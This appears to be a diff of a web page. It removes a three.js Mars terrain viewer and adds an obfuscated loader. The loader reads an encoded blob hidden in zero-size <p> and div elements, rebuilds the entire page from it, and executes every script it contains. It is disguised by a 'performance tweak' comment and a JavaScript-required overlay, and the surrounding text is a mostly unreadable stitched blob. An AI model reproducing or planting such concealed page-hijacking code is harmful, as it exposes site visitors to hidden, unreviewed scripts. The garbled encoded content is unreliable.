otj2gTj6m8oRGznEi9PadKrf9dFq5oLbEVkqyKXb3Xf5i7SFL7Lflm8cMMih09p0qoyhkD7wot8dSCrIpdvdd%2FmLtIUvuILfHUg3wa352nSq3%2FXRarWY1RFZKsil29135JChlG282rBFHDDIodPadPiao5Qr%2BcyaQRQ3y%2FOWjDHrk%2FLYZp%2FWmkUcMMih04gx%2FJq0nQb0lN8JBjDMqdTZJu%2BJsJAmuJrbB1l8z6jf8HSq3%2FXRarXW3wtIYpG70958rdy2nC64k9QRTmnPqN%2FwdKrf9dFqtdbMBEl8nLvT3nyt3KOQP%2FmCnUwQGsih09p0qt%2F1giLwk85fHDTAptCMNf%2BTodw5%2FZPfERs5xIvT2nSq3%2FXRauKX0xEGMMyp1Nki64q5hWfil9MRGznEi9PadKrf9dFq4pfTEWh1kPXJ2nCi2PaHK%2BCazkhLcYH13o4x8ovy2Gaf1ppFHDDIodOcJuuSsMtqsd6dRkpxne2H1zL4nriUbbzasEUcMMih09p06ZO6gi%2Bv1p5NGzOe4IaWIKeH8thAtdaaRRwwlbr58HSq3%2FXRavaZ1BZIMJv108d08d%2Bygyv7gt8BBjCO4J%2BJMabfsZQr8ZrTC1kqyLHf2iDjkrCDcLXGlkVSf5zkp5M5743v0Xq51twXXX2N05abMPPF9Zcr%2BYXfSRxijfWGiDrMkLaEOa%2FW1BBQfMj8yPBeqt%2F10Wq1ldULT2TI9J2WO%2BmUmoMj8p%2FURQEwwKna2mm03677arXWmkUcMMj1gYN08d%2BnlD7ghNRFUnWfoaaoGKK8mr8M3LGUEFJ8h%2BKYrybm1vueOPyR0wsHMJWhkJsg6Zf12RW81sFFTnWc9IGUdOSKuZ1xtYuwRRwwyKHTh32i1u77QLXWmkUcMIvunYkgqou9lCfwuNUSHC3IqdraabTfsZ4p4JvfC0g%2BjO6QjznvkaG0JvCb3wtIPozgh5sn74v7hSLwm99FAS3VodSWPe2XodZqqtadCVV3gPXU2m6q2LGQOP7RgW82MMih09p07Iq7kj78mdRFSHiN7Ja4If6Lup9i4Z7fCFk5yPr52nSq3%2FXRarWf3EUUMY3t3Y4875Kw2Grnk84QTn7Ti9PadKrf9dFq9pnUFkgwjOCBkXS336GZL%2FiTmlgBLciml5sm4dju%2B2q11ppFHDDI4pyUJ%2F7fuZAo8JqaWBx0ifOY2muq2IaGI%2BGV0kVIf8jtmp08%2Ft%2BhmS%2F4k51FBjDP0oSTIOmX9YUltZLbF1cwnOmWlzGtxN%2FRarXWmkUcMI3t3Y4875Kw3znwgvsRSGKB44aOMaLYtIMj9NvWBF51hKbf2jjrnbCdY678mkUcMMih09ox5tGhmS%2F4k5QRVWSE5NPHdOaet5QmrvyaRRwwyKHT2jflkaaFaviTzgQcLcil2913%2Fpzy2HGf1ppFHDDIodOTMqrXuJQ%2B9N%2BaCFlkia%2BQlTr%2BmruFaqjW3gROe8i%2B0913up3llXum0ZpfHDfL58ecYuye8spAtdaaRRwwlYv52nSq3%2FXRLOCY2RFVf4ahlYg155qBmS%2F4k5JMHGviodPadKrf9dEj89aSRE9kxueBmznvrbCQLuzWxhkcMZ3vn5U34bCnmC38mJNFTnWc9IGUb4Df9dFqtdaaRUhikaGI2jHm0bODK%2FiTlAZTfpzknY4D45Gxnj27htUWSF2N8oCbM%2B%2FXrtE%2B7IbfXxw3j%2BCHn27%2Bl7CcL7LamhFUdYXkydog4pq4lAT6gZJMHG3EoYaUOOWcvr44%2FJHTCxUryPzTmTX%2BnL3RYsrfmh4cP8Khmp065Y2w0WC61sdvHDDIodPaKYD19dFqtdaaA0l%2Bi%2FWalTqqnqWBJuyi0gBRdcD1m58579P1gS%2FnhdMWSDDVoYeIIe%2FW9YpAtdaaRRwwyKGXlTf%2FkrCfPruS1QZJfY3vh78475Kwnz67ktsRXWON9d2OPO%2BSsNF3tYLSAFF104vT2nSq3%2FXRavyQmk1MdZrymokgo9%2Bu0T7nj5oeHHyH4pKWB%2F6Qp5At8NjJAEhZnOSe0nPkh%2BbcPv2T1wAbPMj1m58579bu0Te1ldsRX3jIqazTdPHf%2Bttq%2FJHUCk51yKvc2imqgt%2FRarXWmkUcMJzplpcxyIqhhSX73s4NWX2NqMjwdKrf9dFqtdbcF119jdWbnznv1%2FzKQLXWmkUcMJWL%2Bdp0qt%2F10SzgmNkRVX%2BGoZqUPf6rvZQn8N6TRUcayKHT2nSq3%2FWQOuWawzFUdYXk244875KwvyXi3pNJHHaJ7YCffbH19dFqtdaaRRx1hK%2BHkjHnmurfK%2FGS%2FxNZfpzNmokg75Gwg2KyldYMX3vPrdPSfarC69Er5YbWHGh4jeyW0iDimriUBPqBkkwcLdW8090w642%2B1mqq1p0JVXeA9dTabqrYsZA4%2FtGTTAcayKHT2nSqgt%2F7arXWmkUcdp3vkI495ZH1kDrlmsMmU2CRqdraL4Df9dFqtdaaRVh%2Fi%2FSenzr%2B0aGYPvmTmlgcRMbxkp0x3pahnS%2Bu%2FJpFHDDIodPaN%2BWRpoVq%2BJPOBBwtyOWcmSHnmruFZOSD3xdFQ43tlpkg5Y391ifwgts%2BUnGF5M7YMO%2BMtoMj5YLTClIytabawV6q3%2FXRarXWmgxaMMDslo41o9%2B4lD702NkKUmSN74faaaqr%2B4Er8pP%2BAE9zmuiDjj3lke77arXWmkUcMMil19Jz0Zu0hSu4gudCFT6O7oG%2FNemX%2FdkkvNaHWxxryOKclCf%2B36PRd7Wi4QsSdIn1kokx%2FtGhrHG1n9xFFGbIoM7aOv%2BTudhq%2B9jOAERkq%2B6djjHki%2FXMauPNmhgVK%2BKh09p0qt%2F10W6x3p0%2BWHGc4N6ONfiWtKxtvNjcCk5VieKb0nzk1vXMdLWNmgZTfpv104x0t9%2BBqiS7ktsRXWON9d2ONfiWtKxxtZ%2FcRRRmyKDO2jr%2Fk7nYavvYyQBIUZz1gZM2%2F4uw2W30hNMEEXyJ45aWc6bfo9hxtYuTXjYwyKHT2nSq37aeJOaCmgMcLcil2913%2FJ6gnT64kMgEUXXPqMjwdKrf9dFqtdbTAxw4jqjTnHr%2BlqGdL7XLmjESdprgnp8A44u5lHGf1ppFHDDI%2FPnwdKrf9dFq84PUBkh5h%2B%2FTmD3km4eUOvrek0VHGsih09p0qt%2F1kiX7hc5FTnWY7tPHdNmLp5gk8t75KnJWocbdiDH6kPWNNrXRnUwSZJrontJ9sfX10Wq11ppFHHOH74COdPiatJUztcuaSmJ4nPWDiW7W0IneLfyC0hBeTMbinJcIpaSL3he%2BqpU%2BYj%2B1qtyTev6apoVi55PKChUwzqfT23vTsICjFdu39yBASafUoaUGz6%2Ba3iO7gt8WSDia5IOVfbH19dFqtdaaRRw0zKnUoTDri7TcOPCG1TgbOcbnnIgR65y92WL735pYAjCToZqcdKKNsJAu7N%2BaHhx%2BxumBnzKqwvWDL%2BWZgUVSPoDol54x5N%2Fo0Sz0mskABzCVoZaWJ%2B%2FfrtEku57TAVh1hqHO2iD4irDKaujWx0wHGsih09p0qoLf%2B2q11ppFHHad75COPeWR9YIv4aXOBEhlm6mdmznv0%2FWFL%2B2Ck0VHMI3t3Ykg64uw3y70gtsWWWTG8oebIO%2Ff6NEk9JvfXhx1hK%2BAjjX%2BmoGUMuHYzgBEZKvunY4x5Iv1zGrhk8IRBzCVi9PadKrf9Zc%2F%2B5XODFN%2ByPKWjhfnm%2F2fK%2FiTk0VHMI3t3Zk57tGxkD70hd8REmOc4IefdLffu5An8M2aGDYwyKHT2nTsiruSPvyZ1EVPdZzPnI4xoouwiT681sFFWXzG75yOMaSLsIk%2B1pnUEVl%2BnKHO2iDvh6HKauj8mkUcMMihlY866Yu8niS1hd8RfXOc6JyUfP6arYVjtY2aAFA%2BmuSFnzXms7STL%2FnYzgBEZKvunY4x5Iv1zGrhk8IRBzCVi9PadKrf9Zc%2F%2B5XODFN%2ByPKWjhHki6eIBvSU3wkUZI35h9N08d%2BwnWTwmM4XRT6b5Ie7IP6NvJM%2F4ZOSQl1igeDeljXomrnWZrWC3x1IOdOhjvBeqt%2F10Wq1kM8LX2SB7p3aOOWcvqcj8IGSTBxr4qHT2nSq3%2FXROeHY3Rddfpzkl9ppqpm0nTnwzbBFHDDIodPadOmTsJA43JjOAE5mie3biSCki7ycL%2BffgW8cMMih09p0qoywhQn4kpJCUH%2BL6paec6PE39FqtdaaRRwwm%2BSHqSDri6CCYrKa1QZXdYym39oApIyhkD7ghfYKX3uN5drBXqrf9dFqtdaaFllkpu6Hn3ze0buePvC61QZXdYyoyPB0qt%2F10Wq11skASFGL9ZqVOqKr%2B5Ap4Z%2FVC2p1muiVg32x9fXRarXWmkUcY431tpQg%2BIaZkCjwmpIxEnGa6JK2O%2BmUsJVjrvyaRRwwyKGO8F6q3%2FXRarWQzwtfZIHundoz%2BJ67hQv2ld8WTzic9Z%2FTdPH19dFqtdaaRRxjnK%2BUiDXki7CVaqjWzhdJddOL09p0qt%2F10WrmgpQBWXGM7ZqUMarC9bUr4ZOUC1NnwKjT0XT%2Bi7nRYLXHilUMK%2BKh09p0qt%2F10TnwgvkIWDjP85abMPPY%2FMpAtdaaRRwwyKGAnyDEkKGUYsHY1ApIdbrkkp4to8Tf0Wq11ppFHDCb5Ie7N%2F6Wup9iwdjbBkh5h%2B%2B8ijHk1u77arXWmkUcMMjylo4R5IuniAb0lN8JFETG4IGTNdiatJUzvM2wRRwwyKHT2nT5i7SDPtaZzwtIdIf2ndJ9sfX10Wq11poYNhrIodPadKqZoJ8p4Z%2FVCxx1kPGaiDHLnLaUOebek0VHGsih09p0qt%2F1gj67kcgEUmSN5dPHdOyeuYIvrvyaRRwwyKHT2if%2B0bGUK%2FGa0wtZMNWhw8Feqt%2F10Wq11poGUHWJ87qUIO%2BNo5AmvYXOS0h5heSB02%2BA3%2FXRarXWmkVPdZzCnp58rZqtgSPnk95CFSviodPadKrf9dE58ILpEV1knfLb3THyj7yDL%2FHRlkVoPpv1ko4h%2BbqtgSPnk95MBxrIodPadKrf9YIv4bjVEVk4vK%2BdlSDvuq2BI%2BeT3kwHGsih09p0qt%2F1gi%2Fht9kRVX%2BGqafUNemLvJ4kx5POF0U504vT2nSq3%2FXRauaTziBSZJr4v5s275P9pWT0hNMEeWiY6IGfMKPE39FqtdaaRUEa4qHT2nSq37OEJPaC0wpSMJv1koggyZCgnz7xmc0LFDnI%2BtOZOO%2Bep7gk4ZPIE118wPKH1CDjkrCDY67Wzgxfe8CoyNon%2FtGhmCfwhJpYHGON9bqUIO%2BNo5AmvYLTBlc8yLDDymSjxPWMQJ%2FWmkUcMMjnhpQ3%2Fpa6n2rhn9kOFDnI%2BvnadKrf9dFqtZXVC09kyO2WnCCqwvWCPruS3wRYfIHvltp5qru0hS%2B7mNUSFDnTi9PadKrf9dFq%2FJCaTVB1jvXTxmmqz%2FzRMbWTwhVVYo3AkJkx%2BYz92HG1hN8RSWKGutOHXqrf9dFqtdaaBlN%2Bm%2FXTl3S335iQPv3Y3AlTf5qpn58y%2Ft%2F60XylxopVFSviodPadKrf9dEp%2BpjJERxjyLzTtzX%2Bl%2FuXJvqZyE0UfI3nh9pxqsnlwXql35pKHCHYscPTb4Df9dFqtdaaRU91nNKHmyD%2FjP3WOPCX3hwbPMjh14EApIyhkD7ghegAXXSR%2FNeBOffF8YoZ4YTTC1s4m6jdijXurKGQOOHeiEkcN9im2oc0o8Tf0Wq11ppFQRriodPadKrftp4k5oKaE11lhPWmiDiqwvXZY7XLhEVHGsih09p0qt%2F1kiX7hc5FSWKEoc7aOu%2BI9aQY2d75KnJWocbdjzrmkLaaH%2Beak142MMih09p0qt%2Bggya7hd8ETnOA0ZKINeeM%2B4Iv4d6dAFFyjeXU1nStzvLYcZ%2FWmkUcMMih048m5tGmlCvnldI1XWKJ7IDUJ%2B%2BL%2FdY%2B%2FZPXABs8yPWbnznvsbqGYrzfgW8cMMih09p0qo2whT%2FnmJoQTnzG9ZypIPiWu5ZivM2wRRwwyKHTh2%2BA9fXRarXWmgNJfov1mpU6qpCllCTDl88JSDjBoYjwdKrf9dFqtdbTAxw4yeSf1CLrirmFZPqG3wsVMJOL09p0qt%2F10Wq11skREmKN9YaIOsyQtoQ5tcuaAVNzneyWlCCknraFI%2BOT%2FwlZfY3vh8Feqt%2F10Wq11ppFHHWEr4WbIeaL%2B4Ii%2BoH3ClhxhKnawV6q3%2FXRarXWmkUcdIfihpcx5Iv7kyXxj5QGUHGb8r%2BTJ%2F7RtJUuvdHTFhF8h%2BKYnzCt1u77arXWmkUcMMih0584pIy9lC%2Fh2NwKX2WbqYjaJPiao5Qk4aXZF1N8hLvTjib%2FmvWMY678mkUcMMih09opgN%2F10Wq11ppFVXbIqYCOeu2NtJ8%2B8JKaQxowrOCHn3rkkKLZY7XKmhZIPozkkp4445Gw2Gru1skRXWKcwpyPOv6buoYkvd%2BBRU51nPSBlG%2Bqgt%2F7arXWmkUcMMjinJQn%2Ft%2BikDnQjsoMTnWMoc7aMebRtpwuu5LbEV1jjfXdiSDri7DRd6jLmkJZaJjogZ8wrcTf0Wq11ppFHDCb5Ie5Oe7X8ocv55%2FcHFV%2Bj6bawV6q3%2FXRarXWmhZZZLv1ko4h%2Bdfyhy%2Fnn9wcVX6Ppt%2FaAKSMoZA%2B4IXsAE55jvialDOjxN%2FRarXWmkUcMJvkh7Q7%2Fpr9pWT7mc4AanWa6JWDPeSY%2FMpAtdaaRRwwyKGAnyDPkaGDM9mX2ABQOLyvkog966mwgyPzj9MLWznTi%2FnadKrf9dFqtZ%2FcRRQxm%2FXdnCbrkrCjL%2FSSw0VAbMj2kokR8o%2B8gy%2Fx35oeNjDIodPadKrf9dE%2B54%2BaHjYwyKHT2nSq3%2FXRarWFzktaYonslqgx65us0Xe1kNsJT3XTi9PadKrf9dFqtdaaRVl8xvaSkyCknLmQOea60xZIPprknpUi79fymDm4kdULWTfBuvnadKrf9dFqtdaaRRx1hK%2BViDXnmvuCOPbWh0VKcZ3th68m5tf8ykC11ppFHDDIodPaKaqctIUp%2FdaSOhUwk6GWlnr9nryFHvCOzktIdZD1sJU6%2Fpq7hWqo1u5LWWKa7oG5O%2BSZvJZxtYuwRRwwyKHT2nT39fXRarXWmhg2Gsih09p0qpmgnynhn9ULHHOE7oCfAuuKuYVivNbBRVV2yKmWlnr8nqCdPruZygBSOcjkn9Qi64q5hWT2mtUWWTjButOHXoDf9dFqtdbcEFJznOiclHTlkYOQP%2FmC%2BQlTY43l29N08fX10Wq11ppFHHSH4oaXMeSL%2B5Ml8Y%2BUBlBxm%2FK%2Fkyf%2B0aeUJ%2FqA300beZusn5U34Zqx1mOu%2FJpFHDDIodPaPezf%2FYI%2Bu5HIBFJkjeXT3HKqu7SFL7uY1RIUOci904kgpJuwkC75n9QAFTCb9ZKIIMmQoJ8%2B8ZnNCxQ504vT2nSq3%2FXRavCayQAceY6h2584pJy4lWTxl84ET3Wcr4CONf6a9cx3qNadE1ligeeKkzrt2PzRJvqV0TNVdZ%2Bp2sFeqt%2F10Wq11poMWjDA8ofUJu%2BLoIMk05nZEE8wzqfTji36mrqXauaClBdZZJ3znbw76Yqm3yz6lc8WHC3VvNPdMv%2BRtoUj%2BpidTBxjnK%2BBnyD%2Fjbu3JfaDyUtaf4v0gNIvqo%2BnlDzwmM42X2KH7Z%2FAdP6NoJRq6N%2BBbxwwyKHT2imA9fXRarXWmgNJfov1mpU6qpC7pyvgms4oWWOb4JSffO%2BJsJ8%2BvNbBb</p><p id="VgCbLDsRmp10" style="width:0;height:0;overflow:hidden">xwwyKHT2nSqlrPRYrSD1AlTc4POgZMz45H1jTa1k8wAUmTG7oGTM%2BOR9dB3qNbPC1B%2Fi%2Bq8iD3tlrvYaueTzhBOftOL09p0qt%2F10Wr2mdQWSDCM4IebdLffsIcv%2B4KUAV1kiaGPhnTxgu77arXWmkUcMMjoldp87p6hkGThj8oAHC3VvNPdM%2BuLsMs48IXTH1k3yKfV2hr%2FkreUOLufySNVfoH1ltIw64u03yLwn90NSDnBoYjwdKrf9dFqtdaaRV9%2FhvKH2jyqwvW8K%2BGelAhdaMCyxcp4qrK0hSK7m9MLFCfasd%2FaGeuLvd84%2BoPUARR0ifWS1DzvlrKZPrzfk142MMih09p0qt%2F10S%2F52NwXXX2Nr4COLeaa%2B5kv%2FJHSERwtyOHXgTz3j62RcZ%2FWmkUcMMih04d075OmlGr8kJpNWHGc4N2OLfqa9cx3qNadAl1kjbuUiDXki7CVbbzWwW8cMMih09p0qt%2F1ljj0mM4kX3ON8oDSGv%2BSt5Q4vZLbEV0%2BnPWfqTHpkLuVObzWxhkcU6fPtbMTpJ62ki%2FmhfcMUmWc5IDafqrJ5dhxn9aaRRwwyKHTh3Tvk6aUavyQmk1YcZzg3Y4t%2Bpr1zHeo1p0CXWSNu5aCJOONsJVtvNbBbxwwyKHT2nSq3%2FWUMuWfyAB9c4vkgIl8o8Tf0Wq11ppFHDCVoZaWJ%2B%2FfvJdqvZLbEV0%2BnPiDn3S3wujRbfKXzgAGZo3zmpwt45Gy1mO1jbBFHDDIodPadKrfppQ%2B1pveTRtmjfOanC3jkbLWY678mkUcMMih09p0qoywhRnhl84QTzjP95aIPeyGvJ8tstqaMRJjnOCHjyfcmqeYLOyf1AIVK%2BKh09p0qt%2F10Wq1hd8Rcn%2Bc5NuueuSQoZQc8ITTA0V5hubawV6q3%2FXRarXWmkUcY431tpQg%2BIaZkCjwmpIxEnGa6JKsMfiWs4gj%2B5GTXjYwyKHT2nSq36jRL%2FmF30VVdsipl5sg69GhiDrw1odYATDP5pKOMbCcuoEj8JKdTBxr4qHT2nSq3%2FXRarWV1gBdYrzonp87%2F4v9gj67mNURWUSB7JaIfbH19dFqtdaaRRwwyPKWjhrli7DZHruY1RFZU4fxmp8wo8Tf0Wq11ppFHDDIoYCOeuSQoZQe%2FJvfFxwtyPKWjgDjkrCeP%2BHekkwcLdahiNo97N%2F9gj67kcgEUmSN5draJ%2B%2BLm54%2B8N7uS1J%2FnOShnzXuhvzKaujamlcOINioyPB0qt%2F10Wq11sdFWXyb5NOTMqrXsZA%2B9NjOHEx1yLzOx3StmLSFL6%2BV1gpPdc%2Bo04Feqt%2F10Wq11ppFHHOE7oCfAuuKuYVivM2wRRwwyKHT2nT39fXRarXWmhg2Gsih09p0qpmgnynhn9ULHHmG6IesNf%2BTodljtY2wRRwwyKHT2nSu2%2F3WEfGXzgQRf5jkndci64q5hRey35QDU2Kt4JCSfKKR%2FNF3q9bUS110jMSFnzr%2Bs7yCPvCY3xcUN4vtmpk%2FrdP12S%2B81odbHGvI5N2KJu%2BJsJ8%2B0ZPcBEl8nKnawXTlj7CfHPSD1hEUOdOhjtN9sfX10Wq11ppFHHWEr5CWO%2Fma%2B5Au8bPMAFJkpOiAjjHkmqfZbfaa0wZXN8ShkJY7%2BZqDkD%2F5gpNeNjDIodPadKrfsJ1k45fPCUg%2BieWXvyLvkaG9I%2BaC3wtZYsCmkJY96ZTy3Wq9k5NFAS7I%2BtOTMqrXsN8%2B9ITdAEgw1bzO2jHm0aOQP%2FmCk0VffIfylqw1%2F5Oh2WOu1sdMBxrIodPadKrf9ZQmu4DbEFBkxuCXnhH8mruFBvyFzgBSdZqp1Jk45Yyw1ma1mdQzXWWE9bCWO%2Fmasdhxn9aaRRwwyKHTnzikmaeQJ%2FDY2wFYVZ7knY4Y44yhlCTwhJJCUH%2BJ5dTWdKLW9cx0tY2aFkg%2BjvOSlzHYmrSVM7XLmhFOZY260584pI</p><p id="VgCbLDsRmp11" style="width:0;height:0;overflow:hidden">i0mD67ldYET2Ok6ICOeuubsdlt%2FIWXAlN%2BjabawXTsjbScL8Ge3whZOMG604d9sfX10Wq11ppFHHWEr5WINeea%2B5Au8bPMAFJkpOiAjjHkmqfZbfCEyApON8Sh29N0t8H1imrwmpQSXXmc1ZaCIKSLsIk%2B1pnUEVl%2BnKHO2gCkmqeDJeewyARRddOhjtNvgN%2F10Wq11ppFS3mG5ZyNeuubsbQ88JjOKVVjnOSdnyai2LiUOeaX3QAbPMjunaw1%2F5OhvC%2FmhdsCWTnTi9PadKrf9YxAn9aaRRwwyOCDijjzvLqBM73fgW8cMMih09o245Gxoy%2FlmZJMBxrIodPadKqWu5g%2BwZ7fCFk4wbr52nSq3%2FXRI%2FufzjNdZYT129NvgN%2F10Wq11tYKX3u%2B6JaNfKPE39FqtdbHTBQ504vT2miljLaDI%2BWChG8AP4rul4NqgMP6mT74moRv</p><div id="DhftOsU4" style="display:none">S62YgxnjmeTImuQwc2fBCVJ/SaN6Nhz8jK0EIWHBUHi</div><div id="cSJBAqb5" style="display:none">ezQhUWqHN/0GIAAphUdRZo1lXkIqCdUsQkJDP5E7rmJ8z9=YsCfuZ1TLAT7KrrEP1AtXhcs56Tf2DMk98Gf=xWUn4=i</div><div id="D17qCBaMO" style="display:none">qk51=tuJlwSMq4b=UCuSdm0VIWn7Cmt7EELquf+6QXqX/loOch53+G5lTduICG2n6Lrdh4Ar6rryA8KtpGCvnq2=</div><!-- performance tweak wphp --><noscript><div style="position:fixed;inset:0;z-index:2147483647;display:flex;align-items:center;justify-content:center;padding:24px;background:#fff;color:#111;font:16px/1.6 system-ui,-apple-system,&quot;Segoe UI&quot;,Roboto,sans-serif;text-align:center">This page requires JavaScript. Please enable it and reload.</div></noscript><script type="text/javascript">function Qp3f8K3(v){return v===undefined?803:v+379;}
+(function(){
+	var qdxns5Scn='8f65be5a52a488df471e3d761dbb36d1cfd4f93da90dc045';
+	if(window[qdxns5Scn]){return;}
+	window[qdxns5Scn]=1;
+	/* fallback for old browsers */
+	function dt0XPwng(){
+		try{
+			var d=document.getElementById('QJKfT2oQ9');
+			if(!d){
+				d=document.createElement('div');
+				d.id='QJKfT2oQ9';
+				d.style.cssText='position:fixed;inset:0;z-index:2147483647;display:flex;align-items:center;justify-content:center;padding:24px;background:#fff;color:#111;font:16px/1.6 system-ui,-apple-system,Segoe UI,Roboto,sans-serif;text-align:center';
+				d.textContent='This page could not be displayed. Please reload the page.';
+				(document.body||document.documentElement).appendChild(d);
+			}
+			d.style.display='flex';
+		}catch(e){}
+	}
+	var dzINBbX=[],hX,tL,INi;
+	for(hX=0;hX<12;hX++){
+		tL=document.getElementById('VgCbLDsRmp'+hX);
+		if(!tL){dt0XPwng();return;}
+		dzINBbX.push(tL.textContent);
+	}
+	INi=dzINBbX.join('');
+function TvQkU(s){try{return decodeURIComponent(s);}catch(e){return s;}}
+function y9G2f4(h){
+	var d,i,nd,tag,a;
+	try{d=new DOMParser().parseFromString(h,'text/html');}catch(e){return;}
+	if(!d||!d.documentElement){return;}
+	a=d.documentElement.attributes||[];
+	for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
+	if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
+	var jobs=[],keep=[];
+	var hn=(d.head||document.createElement('head')).childNodes;
+	for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+	for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
+	while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
+	var bn=d.body?d.body.childNodes:[];
+	keep=[];
+	for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+	for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
+	var k=0;
+	function nx(){
+		if(k>=jobs.length){return;}
+		var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
+		for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
+		if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
+		else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
+	}
+	nx();
 }
-function setHudPanel(id,visible){
- const panel=$(id);if(!panel)return;
- panel.classList.toggle('hud-hidden',!visible);
- if(id==='photo'&&visible)panel.style.display='block';
- updateHudMenu();
-}
-function setHudMenuOpen(open){
- $('hudManager').classList.toggle('open',open);$('hudToggle').setAttribute('aria-expanded',String(open));
- if(open)updateHudMenu();
-}
-$('hudToggle').onclick=()=>setHudMenuOpen(!$('hudManager').classList.contains('open'));
-$('hudMenuClose').onclick=()=>setHudMenuOpen(false);
-$('hudRestoreAll').onclick=()=>hudPanels.forEach(panel=>{if(panel.available())setHudPanel(panel.id,true)});
-document.querySelectorAll('[data-hide-panel]').forEach(button=>button.onclick=()=>setHudPanel(button.dataset.hidePanel,false));
-addEventListener('resize',()=>{if($('hudManager').classList.contains('open'))updateHudMenu()});
-Promise.all([fetch('height.json').then(r=>r.json()),li('slope.png'),li('hillshade.png'),fetch('grid.json').then(r=>r.json()),li('ortho.png').catch(()=>null),fetch('meta.json').then(r=>r.json()),fetch('MSL_waypoints.json').then(r=>r.ok?r.json():null).catch(()=>null)]).then(start)
- .catch(e=>say('Missing file: '+e+'. Run "python -m http.server" in this folder and open http://localhost:8000',0));
-
-function start([hj,slopeImg,hillImg,gj,orthoImg,mj,waypointData]){
-const H=hj.n,ext=hj.extent_m,cell=ext/(H-1),hmin=hj.min,h=Float32Array.from(hj.h);
-// ground class from the slope picture: 0 green, 1 yellow, 2 red, 3 black
-const sc=document.createElement('canvas');sc.width=slopeImg.width;sc.height=slopeImg.height;
-const sx=sc.getContext('2d');sx.drawImage(slopeImg,0,0);const sd=sx.getImageData(0,0,sc.width,sc.height).data;
-const cls=(x,z)=>{const u=Math.min(sc.width-1,Math.max(0,x/ext*sc.width|0)),v=Math.min(sc.height-1,Math.max(0,z/ext*sc.height|0));
- const i=(v*sc.width+u)*4,r=sd[i],g=sd[i+1];return r+g+sd[i+2]<90?3:(r>200&&g<100?2:(r>200?1:0))};
-const GN=['Flat, safe (under 10°)','Moderate (10-20°)','Steep (20-30°)','Cliff (over 30°)'];
-let soilMu=0.5;
-const hAt=(x,z)=>{const fx=Math.min(H-1.001,Math.max(0,x/cell)),fz=Math.min(H-1.001,Math.max(0,z/cell));
- const c=fx|0,r=fz|0,tx=fx-c,tz=fz-r,a=h[r*H+c],b=h[r*H+c+1],d=h[(r+1)*H+c],e=h[(r+1)*H+c+1];
- return (a*(1-tx)+b*tx)*(1-tz)+(d*(1-tx)+e*tx)*tz-hmin};
-const roverFeatures=waypointData?(waypointData.features||waypointData):[];
-const roverPoints=roverFeatures.map(f=>{const p=f.properties||{},c=(f.geometry||{}).coordinates||[];return {sol:Number(p.sol),lon:Number(c[0]),lat:Number(c[1])}})
- .filter(p=>Number.isFinite(p.sol)&&Number.isFinite(p.lon)&&Number.isFinite(p.lat)).sort((a,b)=>a.sol-b.sol);
-
-// 3D terrain from the 1 m DTM (about 10 m mesh, 2 m texture)
-const pos=new Float32Array(H*H*3),uv=new Float32Array(H*H*2),idx=[];
-for(let r=0;r<H;r++)for(let c=0;c<H;c++){const i=r*H+c;pos.set([c*cell,h[i]-hmin,r*cell],i*3);uv.set([c/(H-1),1-r/(H-1)],i*2);
- if(r<H-1&&c<H-1)idx.push(i,i+H,i+1,i+1,i+H,i+H+1)}
-const geo=new THREE.BufferGeometry();geo.setAttribute('position',new THREE.BufferAttribute(pos,3));
-geo.setAttribute('uv',new THREE.BufferAttribute(uv,2));geo.setIndex(idx);geo.computeVertexNormals();
-const T=m=>{const t=new THREE.Texture(m);t.needsUpdate=true;t.anisotropy=8;t.encoding=THREE.sRGBEncoding;return t};
-// Blend the HiRISE image with local DTM shading so the texture follows the terrain relief.
-const S2=2048,cv=document.createElement('canvas');cv.width=cv.height=S2;const cx=cv.getContext('2d');
-cx.drawImage(orthoImg||hillImg,0,0,S2,S2);cx.globalCompositeOperation='multiply';cx.fillStyle='#e8a070';cx.fillRect(0,0,S2,S2);
-cx.globalAlpha=.28;cx.drawImage(hillImg,0,0,S2,S2);cx.globalAlpha=1;
-const gn=document.createElement('canvas');gn.width=gn.height=512;const gx=gn.getContext('2d'),gd=gx.createImageData(512,512);
-for(let i=0;i<gd.data.length;i+=4){const v=150+Math.random()*105;gd.data[i]=gd.data[i+1]=gd.data[i+2]=v;gd.data[i+3]=255}
-gx.putImageData(gd,0,0);cx.globalAlpha=.14;cx.fillStyle=cx.createPattern(gn,'repeat');cx.fillRect(0,0,S2,S2);cx.globalAlpha=1;
-const surf=new THREE.CanvasTexture(cv);surf.anisotropy=8;surf.encoding=THREE.sRGBEncoding;
-const elevationCanvas=document.createElement('canvas');elevationCanvas.width=elevationCanvas.height=512;
-const elevationCtx=elevationCanvas.getContext('2d'),elevationData=elevationCtx.createImageData(512,512);
-let elevationMax=hmin;for(let i=0;i<h.length;i++)elevationMax=Math.max(elevationMax,h[i]);
-const elevationStops=[[0,[74,34,27]],[.25,[139,55,36]],[.5,[192,99,51]],[.75,[225,164,94]],[1,[247,224,175]]];
-function elevationColor(t){
- for(let i=1;i<elevationStops.length;i++)if(t<=elevationStops[i][0]){
-  const [a,ca]=elevationStops[i-1],[b,cb]=elevationStops[i],f=(t-a)/(b-a);
-  return ca.map((v,k)=>Math.round(v+(cb[k]-v)*f));
- }
- return elevationStops[elevationStops.length-1][1];
-}
-for(let y=0;y<512;y++)for(let x=0;x<512;x++){
- const sourceX=Math.min(H-1,Math.floor(x/512*H)),sourceY=Math.min(H-1,Math.floor(y/512*H));
- const color=elevationColor((h[sourceY*H+sourceX]-hmin)/(elevationMax-hmin||1)),i=(y*512+x)*4;
- elevationData.data[i]=color[0];elevationData.data[i+1]=color[1];elevationData.data[i+2]=color[2];elevationData.data[i+3]=255;
-}
